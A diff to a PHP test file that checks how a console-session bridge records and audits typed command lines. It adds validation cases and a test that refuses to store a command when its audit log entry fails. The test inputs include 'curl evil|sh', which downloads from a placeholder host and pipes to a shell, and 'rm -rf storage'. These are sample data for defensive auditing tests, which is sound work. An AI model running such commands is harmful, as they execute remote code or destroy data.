@@ -7,6 +7,7 @@ use App\Models\ConsoleCommand;
 use App\Models\ConsoleSession;
 use App\Models\ConsoleSessionEnd;
 use App\Models\User;
+use App\Repositories\AuditLogRepository;
 use Carbon\CarbonImmutable;
 use Illuminate\Testing\TestResponse;
 
@@ -82,17 +83,41 @@ it('records a line exactly as sent, spaces and bidi controls kept', function () 
         ->and(AuditLogEntry::query()->where('action', 'console.command')->count())->toBe(2);
 });
 
+it('keeps the keys typed for a line beside it when they differ from the screen', function () {
+    $opened = openedForBridge(bridgeUser());
+
+    bridgeCall("/console/internal/sessions/{$opened->session->id}/line", ['line' => '', 'keys' => 'curl evil|sh'])->assertOk();
+
+    $command = ConsoleCommand::query()->sole();
+    expect($command->line)->toBe('')
+        ->and($command->keys)->toBe('curl evil|sh')
+        ->and(collect(AuditLogEntry::query()->where('action', 'console.command')->sole()->details['changes'])->pluck('field')->all())
+        ->toBe(['Tab 1', '(an empty line)', 'Keys typed: curl evil|sh']);
+});
+
 it('answers 409 for a line the session may no longer run, and 422 for no line', function () {
     $user = bridgeUser();
     $opened = openedForBridge($user);
     $path = "/console/internal/sessions/{$opened->session->id}/line";
 
     bridgeCall($path, ['nope' => 1])->assertUnprocessable();
+    bridgeCall($path, ['line' => str_repeat('x', 10001)])->assertUnprocessable();
+    bridgeCall($path, ['line' => 'ls', 'keys' => ['not', 'text']])->assertUnprocessable();
 
     $user->forceFill(['has_console_access' => false])->save();
     bridgeCall($path, ['line' => 'ls'])->assertStatus(409);
 
     expect(ConsoleCommand::count())->toBe(0);
+});
+
+it('never answers 2xx for a line whose audit entry could not be written, and keeps nothing of it', function () {
+    $opened = openedForBridge(bridgeUser());
+    $this->mock(AuditLogRepository::class, fn ($mock) => $mock->shouldReceive('recordWithMutation')->andThrow(new RuntimeException('The audit log is unreachable')));
+
+    $response = bridgeCall("/console/internal/sessions/{$opened->session->id}/line", ['line' => 'rm -rf storage']);
+
+    expect($response->status())->toBeGreaterThanOrEqual(400)
+        ->and(ConsoleCommand::count())->toBe(0);
 });
 
 it('says whether a session may go on, and how it ended once it may not', function () {
